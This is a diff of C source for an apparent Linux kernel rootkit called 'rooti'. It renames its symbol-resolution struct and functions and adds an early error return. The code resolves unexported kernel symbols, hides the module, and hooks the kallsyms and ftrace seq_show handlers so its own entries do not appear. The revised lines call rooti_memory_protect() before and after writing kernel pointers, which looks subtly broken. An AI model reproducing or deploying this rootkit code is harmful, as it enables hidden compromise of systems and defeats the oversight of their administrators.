@@ -426,7 +426,7 @@ static int hook_ftrace_seq_show(struct seq_file *m, void *v)
     }
 
     if (iter->flags & FTRACE_ITER_TOUCHED &&
-        rec->ip == (unsigned long)rooti_sym_repo.kallsyms_lookup_name) {
+        rec->ip == (unsigned long)rooti_syms.kallsyms_lookup_name) {
         return 0;
     }
 
@@ -471,9 +471,10 @@ static int __init rooti_init(void)
     }
     proc_inode = path.dentry->d_inode;
 
-    err = rooti_resolve_unexported_syms();
+    err = rooti_syms_resolve();
     if (err) {
-        ROOTI_DEBUG("rooti_resolve_unexported_syms failed: %d", err);
+        ROOTI_DEBUG("rooti_syms_resolve() failed: %d", err);
+        return err;
     }
 
     err = rooti_install_func_hooks(rooti_func_hooks, ARRAY_SIZE(rooti_func_hooks));
@@ -491,13 +492,13 @@ static int __init rooti_init(void)
 #ifndef ROOTI_DEBUG_SHOWME
     rooti_hideme();
 
-    orig_kallsyms_seq_show = rooti_sym_repo.kallsyms_op->show;
-    orig_ftrace_seq_show = rooti_sym_repo.show_ftrace_seq_ops->show;
+    orig_kallsyms_seq_show = rooti_syms.kallsyms_op->show;
+    orig_ftrace_seq_show = rooti_syms.show_ftrace_seq_ops->show;
 
-    rooti_unprotect_memory();
-    rooti_sym_repo.kallsyms_op->show = hook_kallsyms_seq_show;
-    rooti_sym_repo.show_ftrace_seq_ops->show = hook_ftrace_seq_show;
-    rooti_protect_memory();
+    rooti_memory_protect();
+    rooti_syms.kallsyms_op->show = hook_kallsyms_seq_show;
+    rooti_syms.show_ftrace_seq_ops->show = hook_ftrace_seq_show;
+    rooti_memory_protect();
 #endif
 
     ROOTI_DEBUG("init");
@@ -513,10 +514,10 @@ error_install_func_hooks:
 static void __exit rooti_exit(void)
 {
 #ifndef ROOTI_DEBUG_SHOWME
-    rooti_unprotect_memory();
-    rooti_sym_repo.kallsyms_op->show = orig_kallsyms_seq_show;
-    rooti_sym_repo.show_ftrace_seq_ops->show = orig_ftrace_seq_show;
-    rooti_protect_memory();
+    rooti_memory_protect();
+    rooti_syms.kallsyms_op->show = orig_kallsyms_seq_show;
+    rooti_syms.show_ftrace_seq_ops->show = orig_ftrace_seq_show;
+    rooti_memory_protect();
 #endif
 
     rooti_uninstall_func_hooks(rooti_func_hooks, ARRAY_SIZE(rooti_func_hooks));
